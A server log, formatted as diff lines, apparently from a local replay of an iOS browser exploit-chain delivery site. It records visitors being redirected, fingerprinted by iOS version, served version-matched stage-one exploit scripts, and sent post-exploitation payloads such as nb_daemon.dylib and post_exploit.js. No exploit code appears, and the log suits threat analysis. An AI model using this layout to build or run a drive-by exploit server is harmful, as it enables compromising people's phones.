+[2026-12-28 05:07:26] POST /report from 127.0.0.1 (341 bytes) (device: ios-9ed4e792ad5437148a7c60d1c2b8684d) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:07:26] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:07:26] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:07:26] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:07:27] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:02] GET /ch/lc01 from 127.0.0.1 (device: ios-8a078191d89b5f7d31b4a87d133a519d)
+[2026-12-28 05:09:02] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:09:02] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:09:02] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:02] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:02] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:02] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:03] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=13.0 ch=- path=/group.html
+[2026-12-28 05:09:03] POST /api/exploit-logs from 127.0.0.1 (157 bytes) (device: IOS8A078191D89B5F7D31B4A87D133A519D) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:03] [EXPLOIT-LOGS] saved 1 lines | device_uuid=IOS8A078191D89B5F7D31B4A87D133A519D | received=1
+[2026-12-28 05:09:03] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:04] [REQUEST] "GET /7d8f5bae97f37aa318bccd652bf0c1dc38fd8396.js?5lo=0 HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:04] POST /report from 127.0.0.1 (341 bytes) (device: ios-8a078191d89b5f7d31b4a87d133a519d) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:04] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:04] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:05] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:05] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:32] GET /ch/lc01 from 127.0.0.1 (device: ios-a86f81649b721d45d4779abbceca67af)
+[2026-12-28 05:09:32] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:09:33] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:09:33] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:33] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:33] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:33] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:34] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=14.0 ch=- path=/group.html
+[2026-12-28 05:09:34] POST /api/exploit-logs from 127.0.0.1 (157 bytes) (device: IOSA86F81649B721D45D4779ABBCECA67AF) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:34] [EXPLOIT-LOGS] saved 1 lines | device_uuid=IOSA86F81649B721D45D4779ABBCECA67AF | received=1
+[2026-12-28 05:09:34] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:34] [REQUEST] "GET /7d8f5bae97f37aa318bccd652bf0c1dc38fd8396.js?nvz=1 HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:34] POST /report from 127.0.0.1 (341 bytes) (device: ios-a86f81649b721d45d4779abbceca67af) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:35] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:35] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:35] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:35] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:58] GET /ch/lc01 from 127.0.0.1 (device: ios-507a59517a08a32ca98c5a556acda275)
+[2026-12-28 05:09:58] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:09:59] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:09:59] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:59] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:59] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:09:59] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:00] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=15.1.1 ch=- path=/group.html
+[2026-12-28 05:10:00] POST /api/exploit-logs from 127.0.0.1 (159 bytes) (device: IOS507A59517A08A32CA98C5A556ACDA275) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:00] [EXPLOIT-LOGS] saved 1 lines | device_uuid=IOS507A59517A08A32CA98C5A556ACDA275 | received=1
+[2026-12-28 05:10:00] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:00] [REQUEST] "GET /7d8f5bae97f37aa318bccd652bf0c1dc38fd8396.js?i1id=0 HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:00] POST /report from 127.0.0.1 (343 bytes) (device: ios-507a59517a08a32ca98c5a556acda275) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:00] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:00] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:01] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:01] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:24] GET /ch/lc01 from 127.0.0.1 (device: ios-c0c3a5568fd0c6109a72c51a209dd7fd)
+[2026-12-28 05:10:24] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:10:25] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:10:25] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:25] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:25] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:25] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:26] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=15.2 ch=- path=/group.html
+[2026-12-28 05:10:26] POST /api/exploit-logs from 127.0.0.1 (157 bytes) (device: IOSC0C3A5568FD0C6109A72C51A209DD7FD) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:26] [EXPLOIT-LOGS] saved 1 lines | device_uuid=IOSC0C3A5568FD0C6109A72C51A209DD7FD | received=1
+[2026-12-28 05:10:26] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:26] [REQUEST] "GET /Stage1_15.2_15.5_jacurutu.js?pve=0 HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:27] POST /report from 127.0.0.1 (341 bytes) (device: ios-c0c3a5568fd0c6109a72c51a209dd7fd) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:27] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:27] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:27] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:28] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:55] GET /ch/lc01 from 127.0.0.1 (device: ios-feaa5f571d15486ef8ca26ab9673be16)
+[2026-12-28 05:10:55] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:10:56] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:10:59] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:59] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:59] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:10:59] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:01] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=15.6 ch=- path=/group.html
+[2026-12-28 05:11:01] POST /api/exploit-logs from 127.0.0.1 (157 bytes) (device: IOSFEAA5F571D15486EF8CA26AB9673BE16) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:01] [EXPLOIT-LOGS] saved 1 lines | device_uuid=IOSFEAA5F571D15486EF8CA26AB9673BE16 | received=1
+[2026-12-28 05:11:01] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:02] [REQUEST] "GET /Stage1_15.6_16.1.2_bluebird.js?2l02=1 HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:12] GET /ch/lc01 from 127.0.0.1 (device: ios-d78aef19e69c03a57471f2a2b7df8d1e)
+[2026-12-28 05:11:12] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:11:13] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:11:13] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:13] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:13] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:13] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:14] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=16.2 ch=- path=/group.html
+[2026-12-28 05:11:14] POST /api/exploit-logs from 127.0.0.1 (157 bytes) (device: IOSD78AEF19E69C03A57471F2A2B7DF8D1E) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:14] [EXPLOIT-LOGS] saved 1 lines | device_uuid=IOSD78AEF19E69C03A57471F2A2B7DF8D1E | received=1
+[2026-12-28 05:11:14] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:14] [REQUEST] "GET /Stage1_16.2_16.5.1_terrorbird.js?846n=1 HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:15] POST /report from 127.0.0.1 (341 bytes) (device: ios-d78aef19e69c03a57471f2a2b7df8d1e) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:15] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:15] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:15] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:16] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:42] GET /ch/lc01 from 127.0.0.1 (device: ios-c2fdf9254db78a6643a42d3dd3dba37f)
+[2026-12-28 05:11:42] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:11:42] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:11:42] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:42] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:42] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:42] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:43] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=16.6 ch=- path=/group.html
+[2026-12-28 05:11:43] POST /api/exploit-logs from 127.0.0.1 (157 bytes) (device: IOSC2FDF9254DB78A6643A42D3DD3DBA37F) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:43] [EXPLOIT-LOGS] saved 1 lines | device_uuid=IOSC2FDF9254DB78A6643A42D3DD3DBA37F | received=1
+[2026-12-28 05:11:43] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:44] [REQUEST] "GET /Stage1_16.6_17.2.1_cassowary.js?a0c5a9kp=0 HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:53] GET /ch/lc01 from 127.0.0.1 (device: ios-f820e4c83391f99c48d910f31d6e16fb)
+[2026-12-28 05:11:53] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:11:53] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:11:54] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:54] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:54] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:54] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:55] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=17.2 ch=- path=/group.html
+[2026-12-28 05:11:55] POST /api/exploit-logs from 127.0.0.1 (157 bytes) (device: IOSF820E4C83391F99C48D910F31D6E16FB) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:55] [EXPLOIT-LOGS] saved 1 lines | device_uuid=IOSF820E4C83391F99C48D910F31D6E16FB | received=1
+[2026-12-28 05:11:55] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:11:55] [REQUEST] "GET /Stage1_16.6_17.2.1_cassowary.js?z3l9j6t=1 HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:12:33] GET /ch/lc01 from 127.0.0.1 (device: ios-7d22b3684c200c40ee7c9b4d08df87cd)
+[2026-12-28 05:12:33] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:12:33] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:12:34] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:12:34] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:12:34] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:12:34] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:12:35] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=13.0 ch=- path=/group.html
+[2026-12-28 05:12:35] POST /api/exploit-logs from 127.0.0.1 (157 bytes) (device: IOS7D22B3684C200C40EE7C9B4D08DF87CD) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:12:35] [EXPLOIT-LOGS] saved 1 lines | device_uuid=IOS7D22B3684C200C40EE7C9B4D08DF87CD | received=1
+[2026-12-28 05:12:35] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:12:35] [REQUEST] "GET /7d8f5bae97f37aa318bccd652bf0c1dc38fd8396.js?czsy04og=1 HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:12:36] POST /report from 127.0.0.1 (341 bytes) (device: ios-7d22b3684c200c40ee7c9b4d08df87cd) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:12:36] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:12:36] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:12:37] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:12:37] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:00] GET /ch/lc01 from 127.0.0.1 (device: ios-bb51cca11ea98ff2cc051cb892e526c8)
+[2026-12-28 05:13:00] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:13:02] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:13:02] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:02] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:02] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:02] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:03] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=14.0 ch=- path=/group.html
+[2026-12-28 05:13:03] POST /api/exploit-logs from 127.0.0.1 (157 bytes) (device: IOSBB51CCA11EA98FF2CC051CB892E526C8) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:03] [EXPLOIT-LOGS] saved 1 lines | device_uuid=IOSBB51CCA11EA98FF2CC051CB892E526C8 | received=1
+[2026-12-28 05:13:03] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:03] [REQUEST] "GET /7d8f5bae97f37aa318bccd652bf0c1dc38fd8396.js?lq9hm=0 HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:03] POST /report from 127.0.0.1 (341 bytes) (device: ios-bb51cca11ea98ff2cc051cb892e526c8) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:03] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:03] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:04] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:04] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:27] GET /ch/lc01 from 127.0.0.1 (device: ios-9bb468a735f600c73fab6625d4d45efc)
+[2026-12-28 05:13:27] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:13:27] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:13:28] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:28] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:28] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:28] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:28] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=15.1.1 ch=- path=/group.html
+[2026-12-28 05:13:28] POST /api/exploit-logs from 127.0.0.1 (159 bytes) (device: IOS9BB468A735F600C73FAB6625D4D45EFC) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:28] [EXPLOIT-LOGS] saved 1 lines | device_uuid=IOS9BB468A735F600C73FAB6625D4D45EFC | received=1
+[2026-12-28 05:13:28] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:29] [REQUEST] "GET /7d8f5bae97f37aa318bccd652bf0c1dc38fd8396.js?ztripcau=1 HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:29] POST /report from 127.0.0.1 (343 bytes) (device: ios-9bb468a735f600c73fab6625d4d45efc) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:29] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:29] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:30] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:31] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:53] GET /ch/lc01 from 127.0.0.1 (device: ios-3ea0411d022d91624cd83e89e8b34fb5)
+[2026-12-28 05:13:53] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:13:54] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:13:54] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:54] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:54] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:54] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:55] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=15.2 ch=- path=/group.html
+[2026-12-28 05:13:55] POST /api/exploit-logs from 127.0.0.1 (157 bytes) (device: IOS3EA0411D022D91624CD83E89E8B34FB5) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:55] [EXPLOIT-LOGS] saved 1 lines | device_uuid=IOS3EA0411D022D91624CD83E89E8B34FB5 | received=1
+[2026-12-28 05:13:55] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:55] [REQUEST] "GET /Stage1_15.2_15.5_jacurutu.js?cgo7z=1 HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:56] POST /report from 127.0.0.1 (341 bytes) (device: ios-3ea0411d022d91624cd83e89e8b34fb5) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:56] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:56] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:56] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:13:57] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:14:22] GET /ch/lc01 from 127.0.0.1 (device: ios-9bd7279a4bd5c948771b6bd116a5eee1)
+[2026-12-28 05:14:22] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:14:22] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:14:23] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:14:23] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:14:23] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:14:23] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:14:23] [IOS-LOG][BOOT] [BOOT] chain=unknown ver=16.2 ch=- path=/group.html
+[2026-12-28 05:14:23] POST /api/exploit-logs from 127.0.0.1 (157 bytes) (device: IOS9BD7279A4BD5C948771B6BD116A5EEE1) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:14:23] [EXPLOIT-LOGS] saved 1 lines | device_uuid=IOS9BD7279A4BD5C948771B6BD116A5EEE1 | received=1
+[2026-12-28 05:14:23] [REQUEST] "POST /api/exploit-logs HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:14:24] [REQUEST] "GET /Stage1_16.2_16.5.1_terrorbird.js?0gc2qio=1 HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:14:24] POST /report from 127.0.0.1 (341 bytes) (device: ios-9bd7279a4bd5c948771b6bd116a5eee1) origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:14:24] [REQUEST] "POST /report HTTP/1.1" 200 - origin=https://www.eecport.com referer=https://www.eecport.com/group.html
+[2026-12-28 05:14:24] [REQUEST] "GET /payloads/nb_daemon.dylib HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:14:25] [REQUEST] "GET /payloads/native_bridge.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:14:25] [REQUEST] "GET /payloads/post_exploit.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:15:21] GET /ch/lc01 from 127.0.0.1 (device: ios-602ced134d8f799a30b28e4c9676e00d)
+[2026-12-28 05:15:21] [REQUEST] "GET /ch/lc01 HTTP/1.1" 302 -
+[2026-12-28 05:15:22] [REQUEST] "GET /group.html HTTP/1.1" 200 -
+[2026-12-28 05:15:22] [REQUEST] "GET /zk/zk-reg.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:15:22] [REQUEST] "GET /zk/zk-chain.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:15:22] [REQUEST] "GET /platform_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
+[2026-12-28 05:15:22] [REQUEST] "GET /utility_module.js HTTP/1.1" 200 - referer=https://www.eecport.com/group.html
